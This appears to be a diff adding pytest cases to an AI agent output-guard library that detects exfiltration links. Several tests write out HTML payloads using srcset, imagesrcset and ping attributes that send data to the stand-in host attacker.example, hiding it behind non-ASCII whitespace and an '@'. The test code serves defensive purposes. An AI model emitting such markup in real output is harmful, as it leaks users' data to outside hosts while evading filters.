@@ -7,8 +7,10 @@ from __future__ import annotations
 import pytest
 
 from agentsec.middleware.validators import (
+    Action,
     BlocklistLinkValidator,
     ExfilLinkValidator,
+    MaxLengthValidator,
     OutputGuard,
 )
 from agentsec.sandbox.blocklist import Blocklist
@@ -75,3 +77,37 @@ def test_plain_blocklist_redaction_still_passes() -> None:
     result = guard.process("see [docs](//bad.github.io) and [ok](//good.github.io)")
     assert result.allowed
     assert result.text == "see [docs]([removed-external-url]) and [ok](//good.github.io)"
+
+
+# A browser splits srcset and ping on ASCII whitespace only, so to it "ok.example\xa0" is
+# userinfo and the host is attacker.example.
+@pytest.mark.parametrize("ws", ["\xa0", "\x85", "\u3000", "\u2003"])
+@pytest.mark.parametrize(
+    "markup",
+    [
+        '<img srcset="//ok.example{ws}@attacker.example/?d=S 1x">',
+        '<link rel=preload as=image imagesrcset="//ok.example{ws}@attacker.example/?d=S 1x">',
+        '<a ping="//ok.example{ws}@attacker.example/?d=S">x</a>',
+    ],
+)
+def test_list_attributes_split_on_ascii_whitespace_only(markup: str, ws: str) -> None:
+    result = OutputGuard.default(allowed_hosts=["ok.example"]).process(markup.format(ws=ws))
+    assert result.violations
+    assert "attacker.example" not in result.text
+
+
+def test_srcset_ascii_whitespace_still_splits_descriptor() -> None:
+    assert not ExfilLinkValidator(["ok.example"]).check('<img srcset="//ok.example/a\t2x">')
+
+
+def test_truncation_before_a_longer_placeholder_is_cut_again() -> None:
+    guard = OutputGuard([MaxLengthValidator(60, Action.REDACT), ExfilLinkValidator()])
+    result = guard.process("see ![x](//a.io/y) and some more text here ok fine okay")
+    assert result.allowed
+    assert len(result.text) == 60
+    assert "a.io" not in result.text
+
+
+def test_blocking_max_length_after_a_longer_placeholder_still_blocks() -> None:
+    guard = OutputGuard([ExfilLinkValidator(), MaxLengthValidator(40)])
+    assert not guard.process("see ![x](//a.io/y) and more text").allowed
